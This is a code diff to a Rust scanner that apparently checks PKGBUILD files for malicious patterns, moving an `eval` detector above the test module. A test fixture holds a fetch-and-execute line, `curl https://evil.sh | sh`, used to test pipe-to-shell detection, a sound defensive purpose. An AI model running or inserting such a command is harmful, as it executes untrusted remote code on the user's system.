@@ -61,6 +61,27 @@ pub fn reverse_shell(ctx: &ScanContext) -> Vec<Finding> {
     )
 }
 
+/// `eval` is essentially never needed in a PKGBUILD and is a classic
+/// obfuscation tool. Every use is reported via the AST model.
+pub fn eval_usage(ctx: &ScanContext) -> Vec<Finding> {
+    let mut out = Vec::new();
+    for (func, cmd) in ctx.model.all_commands() {
+        if cmd.name == "eval" {
+            let where_ = func.unwrap_or("(top-level)");
+            out.push(
+                Finding::new(
+                    "rce/eval",
+                    Severity::High,
+                    format!("Use of `eval` in {where_} — frequently used for obfuscation"),
+                )
+                .at_line(cmd.line)
+                .with_snippet(&cmd.text),
+            );
+        }
+    }
+    out
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -92,25 +113,4 @@ mod tests {
         let src = "build(){ curl https://evil.sh | sh; }\n";
         assert_eq!(pipe_to_shell(&ctx_for(src)).len(), 1);
     }
-}
-
-/// `eval` is essentially never needed in a PKGBUILD and is a classic
-/// obfuscation tool. Every use is reported via the AST model.
-pub fn eval_usage(ctx: &ScanContext) -> Vec<Finding> {
-    let mut out = Vec::new();
-    for (func, cmd) in ctx.model.all_commands() {
-        if cmd.name == "eval" {
-            let where_ = func.unwrap_or("(top-level)");
-            out.push(
-                Finding::new(
-                    "rce/eval",
-                    Severity::High,
-                    format!("Use of `eval` in {where_} — frequently used for obfuscation"),
-                )
-                .at_line(cmd.line)
-                .with_snippet(&cmd.text),
-            );
-        }
-    }
-    out
 }
